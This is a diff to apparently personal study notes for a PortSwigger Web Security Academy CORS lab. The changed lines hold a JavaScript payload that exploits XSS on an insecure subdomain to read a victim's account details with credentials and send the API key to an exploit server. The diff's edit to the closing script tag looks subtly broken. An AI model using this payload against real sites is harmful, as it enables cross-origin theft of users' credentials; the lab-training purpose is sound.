@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   CORS with Trusted Insecure Protocols notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: shuffle
@@ -120,7 +120,7 @@ Redirect to the URL to exploit with the `apiKey` variable containing the encoded
 
 ```javascript
 <script>
-document.location = 'http://stock.0a550036047e216980caa86b00fb0073.web-security-academy.net/?productId=%3Cscript%3Evar%20req=new%20XMLHttpRequest();req.onload=function(){location=%27https://exploit-0a1d009204a3210b802ca7e301e500cd.exploit-server.net/?apiKey=%27%2bbtoa(req.responseText);};req.open(%27GET%27,%27https://0a550036047e216980caa86b00fb0073.web-security-academy.net/accountDetails%27,true);req.withCredentials=true;req.send();%3C\/script%3E&storeId=1';
+document.location = 'http://stock.0a550036047e216980caa86b00fb0073.web-security-academy.net/?productId=%3Cscript%3Evar%20req=new%20XMLHttpRequest();req.onload=function(){location=%27https://exploit-0a1d009204a3210b802ca7e301e500cd.exploit-server.net/?apiKey=%27%2bbtoa(req.responseText);};req.open(%27GET%27,%27https://0a550036047e216980caa86b00fb0073.web-security-academy.net/accountDetails%27,true);req.withCredentials=true;req.send();%3C//script%3E&storeId=1';
 </script>
 ```
 
